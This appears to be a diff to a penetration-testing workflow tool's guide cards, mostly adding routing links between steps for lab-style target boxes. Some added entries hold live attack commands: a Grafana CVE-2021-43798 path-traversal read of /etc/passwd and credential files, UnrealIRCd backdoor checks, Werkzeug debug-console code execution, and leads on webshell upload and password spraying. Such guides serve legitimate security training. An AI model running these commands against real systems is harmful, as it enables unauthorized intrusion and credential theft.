@@ -452,7 +452,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Open ports identified - import scans/alltcp.xml into the service panel so the relevant guides surface. Record it in Evidence, then: Targeted service and version detection."
+    "when": "Open ports identified - import scans/alltcp.xml into the service panel so the relevant guides surface. Record it in Evidence, then: Targeted service and version detection.",
+    "next": "v3-sa-1"
    },
    {
     "set": "done_none",
@@ -768,7 +769,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A UDP service is genuinely open and recorded — follow its enumeration guide. Record it in Evidence, then: Identify the operating system."
+    "when": "A UDP service is genuinely open and recorded — follow its enumeration guide. Record it in Evidence."
    },
    {
     "set": "done_none",
@@ -819,7 +820,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "OS determined from service evidence and set on the workspace. Record it in Evidence, then: Resolve hostnames and virtual hosts."
+    "when": "OS determined from service evidence and set on the workspace. Record it in Evidence, then: Resolve hostnames and virtual hosts.",
+    "next": "v3-sa-2b"
    },
    {
     "set": "review",
@@ -908,7 +910,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Names resolve and previously broken content now loads. Record it in Evidence, then: Move to service-specific enumeration."
+    "when": "Names resolve and previously broken content now loads. Record it in Evidence, then: Move to service-specific enumeration.",
+    "next": "v4-recon-services"
    },
    {
     "set": "done_none",
@@ -981,7 +984,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Every discovered service has been worked through its own guide. Record it in Evidence, then: Research and review the findings."
+    "when": "Every discovered service has been worked through its own guide. Record it in Evidence."
    },
    {
     "set": "working",
@@ -1374,7 +1377,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "The product and version are identified - go and search that exact string. Record it in Evidence."
+    "when": "The product and version are identified - go and search that exact string. Record it in Evidence.",
+    "next": "v3-recon-searchmap"
    },
    {
     "set": "done_none",
@@ -1402,6 +1406,14 @@
    {
     "cmd": "searchsploit -x '<EDB_ID>'",
     "explanation": "Read the exploit first: confirm it targets your exact version and platform, and see what you have to edit. A blind run can crash a scored machine"
+   },
+   {
+    "cmd": "curl -s --path-as-is http://$IP:3000/public/plugins/alertlist/../../../../../../../../etc/passwd",
+    "explanation": "Port 3000 is Grafana 8.0 to 8.3.0 (the version is on the login page): unauthenticated file read, CVE-2021-43798. Read /etc/grafana/grafana.ini and /var/lib/grafana/grafana.db next for credentials."
+   },
+   {
+    "cmd": "nmap -sV -p '<PORT>' --script 'rmi-dumpregistry,irc-unrealircd-backdoor,auth-owners' $IP",
+    "explanation": "The banner looks like Java RMI (1099), IRC (6667, 6697) or ident (113): dump the RMI registry, test UnrealIRCd 3.2.8.1 for its backdoor, or ask ident which user owns each open port."
    }
   ],
   "conditional": {
@@ -1469,7 +1481,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Anonymous login works, files retrieved, or a writable path identified - pull everything and read it. Record it in Evidence."
+    "when": "Anonymous login works, files retrieved, or a writable path identified - pull everything and read it. Record it in Evidence.",
+    "next": "v6-exp-ftp"
    },
    {
     "set": "done_none",
@@ -1573,7 +1586,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Password authentication offered and you hold a username, or you have found a usable private key - go and authenticate. Record it in Evidence."
+    "when": "Password authentication offered and you hold a username, or you have found a usable private key - go and authenticate. Record it in Evidence.",
+    "next": "v6-exp-ssh"
    },
    {
     "set": "done_none",
@@ -1693,7 +1707,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Confirmed usernames obtained and sanity-checked against a fake name - save them for credential attacks. Record it in Evidence, then: Client-side attacks."
+    "when": "Confirmed usernames obtained and sanity-checked against a fake name - save them for credential attacks. Record it in Evidence.",
+    "next": "v6-exp-mail"
    },
    {
     "set": "done_none",
@@ -1807,7 +1822,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Transfer succeeded, or records recovered another way - put every name into /etc/hosts and rerun web enumeration by name. Record it in Evidence, then: TFTP enumeration."
+    "when": "Transfer succeeded, or records recovered another way - put every name into /etc/hosts and rerun web enumeration by name. Record it in Evidence.",
+    "next": "v3-sa-2b"
    },
    {
     "set": "done_none",
@@ -1906,7 +1922,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A file was retrieved or a write succeeded. Record it in Evidence, then: UDP scanning."
+    "when": "A file was retrieved or a write succeeded. Record it in Evidence.",
+    "next": "v6-exp-tftp"
    },
    {
     "set": "done_none",
@@ -1996,7 +2013,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A session was granted without a password, or finger produced a usable username list. Record it in Evidence, then: SSH enumeration."
+    "when": "A session was granted without a password, or finger produced a usable username list. Record it in Evidence.",
+    "next": "v6-exp-runix"
    },
    {
     "set": "done_none",
@@ -2126,7 +2144,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A real application, a login panel, an upload point or a leaked file - carry it into the web attack cards. Record it in Evidence, then: WordPress deep enumeration."
+    "when": "A real application, a login panel, an upload point or a leaked file - carry it into the web attack cards. Record it in Evidence.",
+    "next": "v3-sa-web0"
    },
    {
     "set": "done_none",
@@ -2253,7 +2272,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A plugin, theme or core version with a known issue, a username, or a leaked path - follow the specific one. Record it in Evidence, then: Kerberos enumeration."
+    "when": "A plugin, theme or core version with a known issue, a username, or a leaked path - follow the specific one. Record it in Evidence.",
+    "next": "v3-web-29"
    },
    {
     "set": "done_none",
@@ -2368,7 +2388,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Valid usernames confirmed, or AS-REP hashes obtained - start cracking and spraying with the names you have. Record it in Evidence, then: POP3 / IMAP email enumeration."
+    "when": "Valid usernames confirmed, or AS-REP hashes obtained - start cracking and spraying with the names you have. Record it in Evidence.",
+    "next": "v6-exp-userspray"
    },
    {
     "set": "done_none",
@@ -2478,7 +2499,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Logged in and read the mail, or the pre-authentication information leaked the host and domain - harvest what is there. Record it in Evidence."
+    "when": "Logged in and read the mail, or the pre-authentication information leaked the host and domain - harvest what is there. Record it in Evidence.",
+    "next": "v6-exp-mail"
    },
    {
     "set": "done_none",
@@ -2563,7 +2585,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Programs are registered - note them, and go to the NFS card if nfs or mountd appear. Record it in Evidence."
+    "when": "Programs are registered - note them, and go to the NFS card if nfs or mountd appear. Record it in Evidence.",
+    "next": "v3-sa-8"
    },
    {
     "set": "done_none",
@@ -2667,7 +2690,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Real account names recovered - save them as your user list for spraying, SMB and web logins. Record it in Evidence, then: SMB enumeration."
+    "when": "Real account names recovered - save them as your user list for spraying, SMB and web logins. Record it in Evidence.",
+    "next": "v6-exp-userspray"
    },
    {
     "set": "done_none",
@@ -2800,7 +2824,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A non-default share you can read or write, a user list, or a confirmed SMB vulnerability - pull the files or follow the vuln up. Record it in Evidence."
+    "when": "A non-default share you can read or write, a user list, or a confirmed SMB vulnerability - pull the files or follow the vuln up. Record it in Evidence.",
+    "next": "v6-exp-smb"
    },
    {
     "set": "done_none",
@@ -2952,7 +2977,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "SNMP answered - harvest processes, software, users and anything credential-shaped, and record the community string. Record it in Evidence."
+    "when": "SNMP answered - harvest processes, software, users and anything credential-shaped, and record the community string. Record it in Evidence.",
+    "next": "v6-exp-snmp"
    },
    {
     "set": "done_none",
@@ -3090,7 +3116,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Objects returned - harvest usernames, group memberships and anything credential-shaped in the attributes. Record it in Evidence, then: rsync enumeration."
+    "when": "Objects returned - harvest usernames, group memberships and anything credential-shaped in the attributes. Record it in Evidence.",
+    "next": "v6-exp-userspray"
    },
    {
     "set": "done_none",
@@ -3188,7 +3215,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A module is readable or writable — record which, and the path it exports. Record it in Evidence."
+    "when": "A module is readable or writable — record which, and the path it exports. Record it in Evidence.",
+    "next": "v6-exp-rsync"
    },
    {
     "set": "done_none",
@@ -3314,7 +3342,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A login worked - dump users and hashes, and on MSSQL test whether the login can reach command execution. Record it in Evidence."
+    "when": "A login worked - dump users and hashes, and on MSSQL test whether the login can reach command execution. Record it in Evidence.",
+    "next": "v6-exp-mssql"
    },
    {
     "set": "done_none",
@@ -3420,7 +3449,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A SID was recovered — record it, then move to credential attacks. Record it in Evidence."
+    "when": "A SID was recovered — record it, then move to credential attacks. Record it in Evidence.",
+    "next": "v6-exp-oracle"
    },
    {
     "set": "done_none",
@@ -3508,7 +3538,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "An export you could mount and read, or one whose options allow UID or root manipulation - work it. Record it in Evidence."
+    "when": "An export you could mount and read, or one whose options allow UID or root manipulation - work it. Record it in Evidence.",
+    "next": "v6-exp-nfs"
    },
    {
     "set": "done_none",
@@ -3611,7 +3642,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A store answered without authentication — record the version and what the data holds. Record it in Evidence."
+    "when": "A store answered without authentication — record the version and what the data holds. Record it in Evidence.",
+    "next": "v6-exp-nosql"
    },
    {
     "set": "done_none",
@@ -3711,7 +3743,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "The proxy relays — record what it reaches that you could not reach directly. Record it in Evidence."
+    "when": "The proxy relays — record what it reaches that you could not reach directly. Record it in Evidence.",
+    "next": "v6-exp-proxy"
    },
    {
     "set": "done_none",
@@ -3798,7 +3831,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A login worked - record it and move to the attack stage below. Record it in Evidence."
+    "when": "A login worked - record it and move to the attack stage below. Record it in Evidence.",
+    "next": "v6-exp-mysql"
    },
    {
     "set": "done_none",
@@ -3906,7 +3940,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Hostname, domain or build recovered, or a credential gives you a desktop - record the names and use the session. Record it in Evidence."
+    "when": "Hostname, domain or build recovered, or a credential gives you a desktop - record the names and use the session. Record it in Evidence.",
+    "next": "v6-exp-rdp"
    },
    {
     "set": "done_none",
@@ -4007,7 +4042,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A login works — record the credential and whether it is superuser. Record it in Evidence."
+    "when": "A login works — record the credential and whether it is superuser. Record it in Evidence.",
+    "next": "v6-exp-postgres"
    },
    {
     "set": "done_none",
@@ -4115,7 +4151,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Desktop obtained, with no password or a guessed one - look at what is already on the screen. Record it in Evidence."
+    "when": "Desktop obtained, with no password or a guessed one - look at what is already on the screen. Record it in Evidence.",
+    "next": "v6-exp-vnc"
    },
    {
     "set": "done_none",
@@ -4220,7 +4257,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A credential authenticates - take the shell and start post-exploitation. Record it in Evidence, then: WinRM exploitation - cashing in a Windows credential."
+    "when": "A credential authenticates - take the shell and start post-exploitation. Record it in Evidence, then: WinRM exploitation - cashing in a Windows credential.",
+    "next": "v6-exp-winrm"
    },
    {
     "set": "done_none",
@@ -4312,7 +4350,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Access granted — a screenshot or window list was captured. Record it in Evidence, then: X11 exploitation - keystrokes and screenshots from an open display."
+    "when": "Access granted — a screenshot or window list was captured. Record it in Evidence, then: X11 exploitation - keystrokes and screenshots from an open display.",
+    "next": "v6-exp-x11"
    },
    {
     "set": "done_none",
@@ -4412,7 +4451,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Service identified and either unauthenticated or exploitable - work the specific path it opens. Record it in Evidence."
+    "when": "Service identified and either unauthenticated or exploitable - work the specific path it opens. Record it in Evidence.",
+    "next": "v6-exp-redis"
    },
    {
     "set": "done_none",
@@ -4498,7 +4538,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Ghostcat file read confirmed — record what was read and whether a write primitive exists. Record it in Evidence."
+    "when": "Ghostcat file read confirmed — record what was read and whether a write primitive exists. Record it in Evidence.",
+    "next": "v6-exp-ajp"
    },
    {
     "set": "done_none",
@@ -4689,7 +4730,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Manager reachable with working credentials - deploy and trigger the application for a shell. Record it in Evidence, then: Tomcat exploitation - manager to WAR to shell."
+    "when": "Manager reachable with working credentials - deploy and trigger the application for a shell. Record it in Evidence, then: Tomcat exploitation - manager to WAR to shell.",
+    "next": "v6-exp-tomcat"
    },
    {
     "set": "done_none",
@@ -4796,7 +4838,69 @@
     "why": "When the timebox keeps expiring"
    }
   ],
-  "priority": 34
+  "priority": 34,
+  "leads": [
+   {
+    "see": "A service banner with an exact product and version",
+    "then": "Research it first - a version-matched public exploit is the fastest foothold",
+    "next": "v3-recon-searchmap"
+   },
+   {
+    "see": "80, 443, 8080 or any HTTP port",
+    "then": "Web first move: fingerprint, dirbust, vhosts",
+    "next": "v3-sa-web0"
+   },
+   {
+    "see": "21 FTP",
+    "then": "Anonymous login, then read and try to write",
+    "next": "v3-sa-6"
+   },
+   {
+    "see": "139 / 445 SMB",
+    "then": "Null and guest sessions, shares, users",
+    "next": "v3-sa-4"
+   },
+   {
+    "see": "161 UDP SNMP",
+    "then": "Walk it for users, processes and command lines",
+    "next": "v3-sa-7"
+   },
+   {
+    "see": "111 / 2049 NFS",
+    "then": "List the exports and mount them",
+    "next": "v3-sa-8"
+   },
+   {
+    "see": "25, 110 or 143 mail",
+    "then": "Enumerate users, then read mailboxes with any credential",
+    "next": "v3-sa-9"
+   },
+   {
+    "see": "1433 MSSQL",
+    "then": "Log in with any credential you hold and check xp_cmdshell",
+    "next": "v3-sa-12"
+   },
+   {
+    "see": "3306 MySQL or 5432 PostgreSQL",
+    "then": "Default and reused credentials, then file read and write",
+    "next": "v6-svc-mysql"
+   },
+   {
+    "see": "6379 Redis",
+    "then": "Unauthenticated access, then write a key or a webshell",
+    "next": "v3-sa-14"
+   },
+   {
+    "see": "A port nmap could not name",
+    "then": "Fingerprint it by hand and search the banner",
+    "next": "v3-sa-14e"
+   },
+   {
+    "see": "Usernames but no password, and a login service open",
+    "then": "Targeted spraying with the names you have",
+    "next": "v6-exp-userspray"
+   }
+  ]
  },
  {
   "id": "v6-exp-ftp",
@@ -4832,7 +4936,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -4919,7 +5029,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -5003,7 +5119,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -5087,7 +5209,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -5157,7 +5285,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -5246,7 +5380,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -5407,7 +5547,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -5496,7 +5642,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -5567,7 +5719,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -5694,7 +5852,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -5766,7 +5930,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -5852,7 +6022,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -5928,7 +6104,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -6003,7 +6185,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -6125,7 +6313,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -6204,7 +6398,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -6283,7 +6483,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -6356,7 +6562,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -6435,7 +6647,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -6508,7 +6726,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -6587,7 +6811,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -6660,7 +6890,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+    "when": "Code execution on the host. Record it in Evidence, then catch a shell on the reverse shell card.",
+    "next": "v3-sa-26"
+   },
+   {
+    "set": "done_find",
+    "when": "A file read or a credential came out of the service. Record it in Evidence, then re-rank the open services with it on the triage card.",
+    "next": "v3-sa-triage"
    },
    {
     "set": "done_none",
@@ -6788,7 +7024,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A real application, admin panel, upload point, backup file, exposed .git, or a new vhost - take it to the matching attack card. Record it in Evidence, then: Manual SQL injection."
+    "when": "A real application, admin panel, upload point, backup file, exposed .git, or a new vhost - take it to the matching attack card. Record it in Evidence."
    },
    {
     "set": "done_none",
@@ -6833,12 +7069,83 @@
    {
     "cmd": "openssl s_client -connect $IP:443 </dev/null 2>/dev/null | openssl x509 -noout -subject -ext subjectAltName",
     "explanation": "On HTTPS: pull hostnames from the TLS cert (CN + SANs) — free vhost/domain names. Add them to /etc/hosts"
+   },
+   {
+    "cmd": "curl -s -o /dev/null -w '%{http_code}\\n' <PROTO>://$IP:<PORT>/console",
+    "explanation": "WHEN the Server header says Werkzeug or Python: 200 here is the debug console. Unlocked, it runs Python as the web user: import os; os.popen('id').read(). Asking for a PIN, it needs a file read (LFI) to compute, so record it as a lead and keep going."
    }
   ],
   "seeAlso": [
    {
     "id": "v4-tool-webrecon",
     "label": "WebRecon, LFIRecon, markprobe"
+   }
+  ],
+  "leads": [
+   {
+    "see": "A named product and version in the footer, header or whatweb output",
+    "then": "Search that exact version before attacking by hand",
+    "next": "v3-sa-25"
+   },
+   {
+    "see": "WordPress, Drupal or Joomla",
+    "then": "Enumerate plugins, themes and users with the CMS card",
+    "next": "v3-sa-20"
+   },
+   {
+    "see": "A login form",
+    "then": "Default and guessed credentials first, then a quote in each field for SQL injection",
+    "next": "v3-sa-24"
+   },
+   {
+    "see": "A quote in a parameter or login field causes an error or a different page",
+    "then": "Manual SQL injection",
+    "next": "v3-sa-15"
+   },
+   {
+    "see": "A parameter that names a file or page (?page=, ?file=, ?include=, ?lang=)",
+    "then": "File inclusion: read /etc/passwd or win.ini, then go for code execution",
+    "next": "v3-sa-16"
+   },
+   {
+    "see": "An upload form",
+    "then": "Upload a webshell, with the bypasses if the extension is refused",
+    "next": "v3-sa-19"
+   },
+   {
+    "see": "Input the server acts on (ping, lookup, convert, export)",
+    "then": "Command injection",
+    "next": "v3-sa-18"
+   },
+   {
+    "see": "/.git/ answers",
+    "then": "Dump the repository and read its history for credentials",
+    "next": "v3-web-35"
+   },
+   {
+    "see": "Backup, .bak, .zip, .old or config files in the dirbust",
+    "then": "Download and read them for credentials and source",
+    "next": "v3-web-36"
+   },
+   {
+    "see": "Tomcat /manager, Jenkins or phpMyAdmin",
+    "then": "Default credentials, then the panel's own route to a shell",
+    "next": "v3-sa-14g"
+   },
+   {
+    "see": "/cgi-bin/ answers",
+    "then": "Shellshock against each script",
+    "next": "v3-web-21"
+   },
+   {
+    "see": "A redirect to a hostname, or a name in the TLS certificate",
+    "then": "Add it to /etc/hosts and enumerate vhosts",
+    "next": "v3-sa-24e"
+   },
+   {
+    "see": "/api/ paths or JSON responses",
+    "then": "Enumerate the API endpoints and test each ID",
+    "next": "v3-sa-24c"
    }
   ]
  },
@@ -7235,6 +7542,10 @@
    {
     "cmd": "lfirecon -t 'http://$IP/index.php?page=FUZZ' --wrappers",
     "explanation": "php://filter source read of the page and the config files, decoded and saved"
+   },
+   {
+    "cmd": "curl -s http://$IP/phpinfo.php | grep -iE 'DOCUMENT_ROOT|disable_functions|allow_url_include|session.save_path|upload_tmp_dir'",
+    "explanation": "A phpinfo page (also try /info.php) answers the questions an LFI needs: the web root to aim a webshell at, whether RFI is possible (allow_url_include On), where session files live for session poisoning, and which functions a shell cannot use."
    }
   ],
   "conditional": {
@@ -7318,7 +7629,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Your server logged the fetch and command output came back - you have RCE, move to a reverse shell. Record it in Evidence."
+    "when": "Your server logged the fetch and command output came back - you have RCE, move to a reverse shell. Record it in Evidence.",
+    "next": "v3-sa-26"
    },
    {
     "set": "done_none",
@@ -7435,7 +7747,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Command output rendered in the page, or a callback landed in your HTTP log - escalate straight to a reverse shell. Record it in Evidence, then: File upload attacks."
+    "when": "Command output rendered in the page, or a callback landed in your HTTP log - escalate straight to a reverse shell. Record it in Evidence.",
+    "next": "v3-sa-26"
    },
    {
     "set": "done_none",
@@ -7550,7 +7863,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "The uploaded file executes and returns command output - move straight to a reverse shell before the box is reverted. Record it in Evidence."
+    "when": "The uploaded file executes and returns command output - move straight to a reverse shell before the box is reverted. Record it in Evidence.",
+    "next": "v3-sa-26"
    },
    {
     "set": "done_none",
@@ -7663,7 +7977,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A plugin, theme or core version with a public exploit, or a usable username list - follow the exploit or go to the login brute force. Record it in Evidence."
+    "when": "A plugin, theme or core version with a public exploit, or a usable username list - follow the exploit or go to the login brute force. Record it in Evidence.",
+    "next": "v3-sa-25"
    },
    {
     "set": "done_none",
@@ -7778,7 +8093,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "49 or configuration data came back - identify the engine, then use its card to push to RCE. Record it in Evidence."
+    "when": "49 or configuration data came back - identify the engine, then use its card to push to RCE. Record it in Evidence.",
+    "next": "v3-web-14"
    },
    {
     "set": "done_none",
@@ -8113,7 +8429,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Your listener was hit, or an internal service responded - enumerate that internal service through the same parameter. Record it in Evidence, then: Directory traversal / path traversal."
+    "when": "Your listener was hit, or an internal service responded - enumerate that internal service through the same parameter. Record it in Evidence."
    },
    {
     "set": "done_none",
@@ -8437,7 +8753,8 @@
   "decision": [
    {
     "set": "done_find",
